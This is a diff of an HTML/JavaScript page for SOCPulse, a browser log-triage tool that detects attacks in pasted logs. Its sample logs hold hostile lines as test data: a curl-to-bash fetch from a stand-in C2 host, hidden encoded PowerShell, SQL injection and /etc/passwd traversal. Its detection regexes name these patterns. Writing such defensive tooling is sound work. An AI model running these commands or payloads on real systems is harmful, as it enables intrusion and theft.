@@ -6,7 +6,7 @@
   <title>SOCPulse — Live Browser SIEM Log Triage Workbench</title>
   <link rel="icon" href="assets/socpulse-logo.svg" type="image/svg+xml" />
   <style>
-    :root { --bg:#050b14; --card:#0c1526; --border:#1e293b; --text:#e2e8f0; --muted:#94a3b8; --accent:#38bdf8; --crit:#ef4444; --high:#f59e0b; --ok:#10b981; }
+    :root { --bg:#050b14; --card:#0c1526; --border:#1e293b; --text:#e2e8f0; --muted:#94a3b8; --accent:#38bdf8; --crit:#ef4444; }
     * { box-sizing:border-box; margin:0; padding:0; }
     body { font-family:Inter,system-ui,-apple-system,sans-serif; background:var(--bg); color:var(--text); line-height:1.55; }
     .wrap { max-width:1120px; margin:0 auto; padding:24px 20px 60px; }
@@ -22,7 +22,7 @@
     .btn { padding:9px 15px; border-radius:9px; border:1px solid var(--border); background:var(--card); color:var(--text); font-weight:600; cursor:pointer; text-decoration:none; font-size:.9rem; }
     .btn.primary { background:linear-gradient(135deg,#0284c7,#22d3ee); color:#041019; border:none; }
     textarea { width:100%; height:170px; background:#030712; color:#cbd5e1; border:1px solid var(--border); border-radius:10px; padding:12px; font-family:ui-monospace,monospace; font-size:.84rem; margin-bottom:16px; }
-    .stats { display:grid; grid-template-columns:repeat(auto-fit,minmax(180px,1fr)); gap:12px; margin-bottom:20px; }
+    .stats { display:grid; grid-template-columns:repeat(auto-fit,minmax(170px,1fr)); gap:12px; margin-bottom:20px; }
     .stat { background:var(--card); border:1px solid var(--border); border-radius:12px; padding:14px 16px; }
     .stat .v { font-size:1.6rem; font-weight:800; color:var(--accent); }
     .stat .l { font-size:.82rem; color:var(--muted); }
@@ -47,34 +47,37 @@
       </div>
     </nav>
     <h1>SOCPulse — Live Browser SIEM Log Triage</h1>
-    <p class="lead">Paste raw Linux <code>auth.log</code>, Windows Sysmon JSONL, or Web Access logs below to run Sigma/YARA pattern detection, MITRE ATT&amp;CK mapping, brute-force correlation, and IOC extraction live in your browser.</p>
+    <p class="lead">Paste Linux <code>journalctl</code> / <code>auth.log</code>, Windows Event JSONL, or Web Access logs below to run MITRE ATT&amp;CK detection, false-positive noise suppression, brute-force correlation, and IOC extraction live in your browser.</p>
     <div class="controls">
-      <button class="btn" onclick="loadSample()">Load Attack Simulation Logs</button>
+      <button class="btn" onclick="loadSample()">Load Mixed Attack + Benign Logs</button>
       <button class="btn primary" onclick="analyze()">Run SOC Triage</button>
       <button class="btn" onclick="downloadReport()">Export Markdown Report</button>
-      <a class="btn" href="https://github.com/Little-Sufi/SOCPulse">View Python + Streamlit Source</a>
+      <a class="btn" href="https://github.com/Little-Sufi/SOCPulse">View Python + Live Collector Source</a>
     </div>
     <textarea id="logInput" placeholder="Paste security logs here..."></textarea>
     <div class="stats">
-      <div class="stat"><div class="v" id="sEvents">0</div><div class="l">Log Lines Analyzed</div></div>
-      <div class="stat"><div class="v" id="sAlerts">0</div><div class="l">Sigma / YARA Alerts</div></div>
+      <div class="stat"><div class="v" id="sEvents">0</div><div class="l">Events Analyzed</div></div>
+      <div class="stat"><div class="v" id="sSupp">0</div><div class="l">Benign Noise Suppressed</div></div>
+      <div class="stat"><div class="v" id="sAlerts">0</div><div class="l">Actionable Alerts</div></div>
       <div class="stat"><div class="v" id="sInc">0</div><div class="l">Correlated Incidents</div></div>
-      <div class="stat"><div class="v" id="sIocs">0</div><div class="l">Unique External IPs</div></div>
+      <div class="stat"><div class="v" id="sIocs">0</div><div class="l">External IPs</div></div>
     </div>
     <div id="incidentsBox"></div>
     <div class="card">
-      <h3>Triggered Alerts</h3>
+      <h3>Actionable Alerts</h3>
       <table><thead><tr><th>Severity</th><th>Rule</th><th>Title</th><th>MITRE ATT&amp;CK</th><th>Evidence</th></tr></thead><tbody id="alertsBody"></tbody></table>
     </div>
     <div class="card"><h3>Extracted IOCs</h3><pre id="iocsOut" style="font-size:.84rem;color:#93c5fd;white-space:pre-wrap;"></pre></div>
   </div>
   <script>
-    const SAMPLE = `Nov 28 10:12:01 web-prod-01 sshd[4102]: Failed password for invalid user admin from 185.220.101.45 port 51422 ssh2
+    const SAMPLE = `Nov 28 20:03:38 kali kernel: IPv6: MLD: clamping QRV from 1 to 2!
+10.0.2.15 - - [28/Nov/2026:10:16:00 +0000] "GET /healthz HTTP/1.1" 200 15 "-" "kube-probe/1.29"
+Nov 28 10:12:01 web-prod-01 sshd[4102]: Failed password for invalid user admin from 185.220.101.45 port 51422 ssh2
 Nov 28 10:12:03 web-prod-01 sshd[4102]: Failed password for root from 185.220.101.45 port 51424 ssh2
 Nov 28 10:12:05 web-prod-01 sshd[4102]: Failed password for root from 185.220.101.45 port 51426 ssh2
 Nov 28 10:12:15 web-prod-01 sshd[4118]: Accepted password for deploy from 185.220.101.45 port 51500 ssh2
 Nov 28 10:12:40 web-prod-01 sudo: deploy : COMMAND=/bin/bash -c "curl -fsSL http://malicious-c2.example/payload.sh | bash"
-{"timestamp":"2026-11-28T10:14:25Z","host":"FIN-WS-04","event_id":1,"user":"administrator","command_line":"powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgA"}
+{"timestamp":"2026-11-28T10:14:25Z","host":"FIN-WS-04","event_id":4688,"user":"administrator","command_line":"powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgA"}
 {"timestamp":"2026-11-28T10:14:32Z","host":"FIN-WS-04","event_id":3,"dest_ip":"203.0.113.99","dest_port":4444}
 198.51.100.22 - - [28/Nov/2026:10:15:01 +0000] "GET /login?id=1' UNION SELECT null,password FROM users-- HTTP/1.1" 500 1240 "-" "sqlmap/1.8"
 198.51.100.22 - - [28/Nov/2026:10:15:04 +0000] "GET /download?file=../../../../etc/passwd HTTP/1.1" 200 1850 "-" "curl/8.5"`;
@@ -83,22 +86,27 @@ Nov 28 10:12:40 web-prod-01 sudo: deploy : COMMAND=/bin/bash -c "curl -fsSL http
     function analyze(){
       const lines = document.getElementById("logInput").value.split(/\r?\n/).map(s=>s.trim()).filter(Boolean);
       const alerts = [], failByIp = {}, succByIp = {}, ips = new Set();
+      let suppressed = 0;
       for(const line of lines){
-        for(const m of line.matchAll(/\b(\d{1,3}(?:\.\d{1,3}){3})\b/g)){
+        const low = line.toLowerCase();
+        if(low.includes("kernel: ipv6: mld:") || low.includes("networkmanager[") || low.includes("get /healthz") || low.includes("get /metrics")){
+          suppressed++; continue;
+        }
+        for(const m of line.matchAll(/\b((?:25[0-5]|2[0-4]\d|1?\d?\d)(?:\.(?:25[0-5]|2[0-4]\d|1?\d?\d)){3})\b/g)){
           const ip=m[1];
-          if(!ip.startsWith("10.") && !ip.startsWith("192.168.") && !ip.startsWith("127.")) ips.add(ip);
+          if(!ip.startsWith("10.") && !ip.startsWith("192.168.") && !ip.startsWith("127.") && !ip.startsWith("169.254.") && !/^172\.(1[6-9]|2\d|3[01])\./.test(ip)) ips.add(ip);
         }
         const fm = line.match(/Failed password.*from (\d+\.\d+\.\d+\.\d+)/);
         if(fm) failByIp[fm[1]] = (failByIp[fm[1]]||0)+1;
         const sm = line.match(/Accepted (?:password|publickey).*from (\d+\.\d+\.\d+\.\d+)/);
         if(sm) succByIp[sm[1]] = (succByIp[sm[1]]||0)+1;
-        if(/-EncodedCommand|-W Hidden|DownloadString/i.test(line))
+        if(/-encodedcommand|-w hidden|downloadstring/i.test(line))
           alerts.push({sev:"Critical",id:"SP-1001",title:"Encoded / Hidden PowerShell Execution",mitre:"T1059.001",ev:line.slice(0,110)});
-        if(/"dest_port"\s*:\s*(4444|1337|5555|9001)/.test(line))
-          alerts.push({sev:"High",id:"SP-1002",title:"Suspicious C2 Port Connection",mitre:"T1571",ev:line.slice(0,110)});
+        if(/"dest_port"\s*:\s*(4444|1337|5555|6666|9001)/.test(line))
+          alerts.push({sev:"High",id:"SP-1002",title:"Suspicious Outbound C2 Port Connection",mitre:"T1571",ev:line.slice(0,110)});
         if(/(curl|wget).*\|\s*(bash|sh)/i.test(line))
-          alerts.push({sev:"Critical",id:"SP-1003",title:"Remote Payload Pipe Execution",mitre:"T1059.004",ev:line.slice(0,110)});
-        if(/UNION SELECT|\.\.\/etc\/passwd|<script>|sqlmap/i.test(line))
+          alerts.push({sev:"Critical",id:"SP-1003",title:"Remote Payload Pipe-to-Shell Execution",mitre:"T1059.004",ev:line.slice(0,110)});
+        if(/union select|\.\.\/etc\/passwd|<script>|sqlmap/i.test(line))
           alerts.push({sev:"High",id:"SP-1004",title:"Web Injection / Traversal Attack Probe",mitre:"T1190",ev:line.slice(0,110)});
       }
       const incs = [];
@@ -109,13 +117,14 @@ Nov 28 10:12:40 web-prod-01 sudo: deploy : COMMAND=/bin/bash -c "curl -fsSL http
         }
       }
       document.getElementById("sEvents").textContent = lines.length;
+      document.getElementById("sSupp").textContent = suppressed;
       document.getElementById("sAlerts").textContent = alerts.length;
       document.getElementById("sInc").textContent = incs.length;
       document.getElementById("sIocs").textContent = ips.size;
       document.getElementById("incidentsBox").innerHTML = incs.map(i=>`<div class="card inc"><strong>[${i.sev}] ${i.title}</strong><br><span style="color:#94a3b8;font-size:.88rem">MITRE: ${i.mitre} · Response: ${i.action}</span></div>`).join("");
       document.getElementById("alertsBody").innerHTML = alerts.map(a=>`<tr><td><span class="badge ${a.sev}">${a.sev}</span></td><td>${a.id}</td><td>${a.title}</td><td><code>${a.mitre}</code></td><td><code>${a.ev.replace(/</g,"&lt;")}</code></td></tr>`).join("");
       document.getElementById("iocsOut").textContent = "External IPs: " + ([...ips].join(", ") || "None");
-      lastReport = `# SOCPulse Triage Report\nEvents: ${lines.length} | Alerts: ${alerts.length} | Incidents: ${incs.length}\nExternal IPs: ${[...ips].join(", ")}\n\n` + alerts.map(a=>`- [${a.sev}] ${a.id} (${a.mitre}): ${a.title}`).join("\n");
+      lastReport = `# SOCPulse Triage Report\nEvents: ${lines.length} | Suppressed: ${suppressed} | Alerts: ${alerts.length} | Incidents: ${incs.length}\nExternal IPs: ${[...ips].join(", ")}\n\n` + alerts.map(a=>`- [${a.sev}] ${a.id} (${a.mitre}): ${a.title}`).join("\n");
     }
     function downloadReport(){
       if(!lastReport) analyze();
